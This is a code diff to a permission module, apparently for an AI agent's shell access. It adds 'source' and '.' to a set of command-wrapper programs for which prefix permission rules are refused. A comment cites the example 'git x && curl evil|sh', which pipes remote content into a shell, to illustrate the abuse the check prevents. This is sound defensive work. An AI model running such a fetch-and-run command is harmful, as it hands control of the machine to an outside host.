@@ -518,8 +518,9 @@ def _restart_resolution_marker(store, request: dict, *, allow: bool) -> bool:
 
 #: A shell word a prefix rule may be built from: no quote, glob or expansion.
 _PLAIN_WORD = re.compile(r"^[A-Za-z0-9_./+:@%,=-]+$")
-#: Programs whose arguments are themselves a command: a prefix rule on them
-#: ('bash -c *', 'env *') would authorize anything at all.
+#: Programs whose arguments are themselves a command, or a script they run
+#: ('source', '.'): a prefix rule on them ('bash -c *', 'env *', 'source *')
+#: would authorize anything at all.
 _COMMAND_WRAPPERS = frozenset(
     {
         "sh",
@@ -542,6 +543,8 @@ _COMMAND_WRAPPERS = frozenset(
         "command",
         "builtin",
         "ssh",
+        "source",
+        ".",
     }
 )
 
@@ -561,7 +564,8 @@ def suggest_patterns(method: str, target: str) -> list[str]:
         # 'git x && curl evil|sh'. Prefixes are offered only for a simple
         # command (quote-aware: the ';' in python3 -c "a; b" is quoted), only
         # from plain words, and never for a program that runs another command
-        # (bash -c, env, sudo, xargs …), where the prefix would be everything.
+        # or a script (bash -c, env, sudo, xargs, source …), where the prefix
+        # would be everything.
         from openai4s.storage.permissions import bash_command_is_simple
 
         toks = target.split()
